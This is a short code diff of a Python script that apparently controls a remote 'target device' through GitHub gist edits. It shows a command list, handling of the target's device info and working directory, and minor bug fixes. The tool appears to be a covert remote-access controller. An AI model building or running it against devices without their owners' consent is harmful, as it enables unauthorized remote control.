@@ -62,7 +62,7 @@ else:
     with open("last_connection_time", "w") as file:
         file.write(t)
 
-print(f"Save the following data in the target device's data.json:\n\n{str(data).replace("'",'"')}")
+print("Save the following data in the target device's data.json:\n\n" + str(data).replace("'", '"'))
 
 
 
@@ -95,7 +95,6 @@ else:
 
 # Step 4: Loop to receive responses
 while True:
-    print(changed)
     if changed:
         with open("last_connection_time") as file:
             last_received_time = file.read().strip()
@@ -107,8 +106,8 @@ while True:
             time.sleep(3)
             continue
     
-        dev_inf = received["deviceinfo"]
-        a = received["pwd"]
+        dev_inf = received.get("deviceinfo", "N/A")
+        a = received.get("pwd", pwd_home)
         a = a.split(pwd_home)
         if a[0] == "":
             path = "~"+pwd_home.join(a[1:])
@@ -181,7 +180,7 @@ COMMANDS
        exit: Terminate the program.
        ipinfo: Show public IP information.
        clear: Clear the terminal screen in target device.
-       print [text]: Prints text in target device"""
+       print [text]: Prints text in target device""")
     else:
         changed = True
         edit_gist(
